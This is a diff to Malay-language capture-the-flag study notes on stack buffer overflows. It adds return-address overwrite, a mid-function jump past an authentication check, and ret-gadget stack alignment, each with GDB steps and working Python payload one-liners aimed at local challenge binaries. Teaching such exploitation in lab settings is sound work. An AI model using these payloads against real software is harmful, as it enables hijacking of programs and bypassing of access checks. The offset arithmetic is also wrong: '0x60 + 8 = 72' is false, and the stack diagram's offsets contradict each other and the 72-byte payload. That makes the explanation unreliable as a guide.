@@ -156,3 +156,105 @@ python3 -c 'print("A" * 49)' | /challenge/target
 
 **Kenapa `sys.stdout.buffer.write` bukan `print`?**
 `print` auto-append `\n` dan encode as text. `buffer.write` hantar raw bytes terus — penting bila payload ada null bytes atau nilai non-printable.
+
+---
+
+## 8. Control Hijack — Overwrite Return Address
+
+Bila takde `win_variable` dalam stack, target jadi **return address** kat `[rbp + 0x08]`. Bila `ret` jalan, CPU lompat ke address yang kita tulis kat situ.
+
+### Stack semasa overflow
+
+```text
+[ LOW ADDRESS ]
+┌─────────────────────────────────────────────┐
+│  [rbp - 0x60]  'A' * 64   ← buffer mula    │
+│  [rbp - 0x20]  'A' * 24   ← buffer habis   │
+│  [rbp - 0x08]  'A' * 8    ← saved rbp      │  ← tertimpa
+│  [rbp + 0x00]  'A' * 8    ← saved rbp slot │  ← tertimpa
+├─────────────────────────────────────────────┤
+│  [rbp + 0x08]  0x401196   ← return address │  ← OVERWRITE ni
+└─────────────────────────────────────────────┘
+[ HIGH ADDRESS ]
+
+Total offset = 0x60 + 8 = 72 bytes padding, lepas tu letak address
+```
+
+### Cari address target dalam GDB
+
+```text
+(gdb) info functions          # list semua function names + addresses
+(gdb) p secret_func           # print address function specific
+(gdb) disas secret_func       # tengok assembly dia
+```
+
+### Payload
+
+```bash
+# raw hex manual (8 bytes, LSB dulu)
+python3 -c 'import sys; sys.stdout.buffer.write(b"A" * 72 + b"\x96\x11\x40\x00\x00\x00\x00\x00")' | ./target
+
+# atau guna struct.pack (tak payah terbalik manual)
+python3 -c 'import sys, struct; sys.stdout.buffer.write(b"A" * 72 + struct.pack("<Q", 0x401196))' | ./target
+```
+
+**Segfault selepas flag tercetak = normal** — `secret_func` dipanggil tanpa `call` yang sah, so masa dia `ret` stack bawahnya ada sampah → crash. Flag dah keluar, tak kisah.
+
+---
+
+## 9. Mid-Function Jump — Bypass Check
+
+Function target ada guard check kat depan:
+
+```c
+void auth_win(int key) {
+    if (key != 0x9999) return;   // ← check ni kita nak bypass
+    // ... print flag
+}
+```
+
+Kalau lompat ke `auth_win` dari awal, check tu fail (register `edi` tak set `0x9999`). Penyelesaian: lompat terus ke address **selepas** `cmp` + `jne`.
+
+### Cari address selepas check dalam GDB
+
+```text
+(gdb) disas auth_win
+```
+
+Output contoh:
+```text
+0x401200 <auth_win>:      push   rbp
+0x401201 <auth_win+1>:    mov    rbp, rsp
+0x401208 <auth_win+8>:    mov    DWORD PTR [rbp-0x4], edi
+0x40120b <auth_win+11>:   cmp    DWORD PTR [rbp-0x4], 0x9999   ← check
+0x401212 <auth_win+18>:   jne    0x401235 <auth_win+0x35>      ← lompat keluar
+0x401214 <auth_win+20>:   lea    rdi, [rip+0xdf9]              ← TARGET ni
+```
+
+Lompat terus ke `0x401214` — skip check sepenuhnya:
+
+```bash
+python3 -c 'import sys, struct; sys.stdout.buffer.write(b"A" * 72 + struct.pack("<Q", 0x401214))' | ./target
+```
+
+### Stack alignment crash (`movaps`)
+
+Kalau crash sebelum flag keluar — probably stack misaligned. `printf`/`puts` guna `movaps` yang require `rsp` aligned to 16 bytes. Melangkau prologue (`push rbp`) buat `rsp` jadi ganjil.
+
+Fix: selitkan address `ret` instruction kosong sebelum target address:
+
+```text
+(gdb) disas       # cari mana-mana `ret` dalam binary
+(gdb) x/i 0x401016   # verify it's a ret
+```
+
+```bash
+# ret gadget dulu, baru target address
+python3 -c 'import sys, struct
+payload  = b"A" * 72
+payload += struct.pack("<Q", 0x401016)   # ret gadget (align stack)
+payload += struct.pack("<Q", 0x401214)   # actual target
+sys.stdout.buffer.write(payload)' | ./target
+```
+
+`ret` extra tu pop 8 bytes dari stack → rsp naik 8 → alignment jadi betul semula.
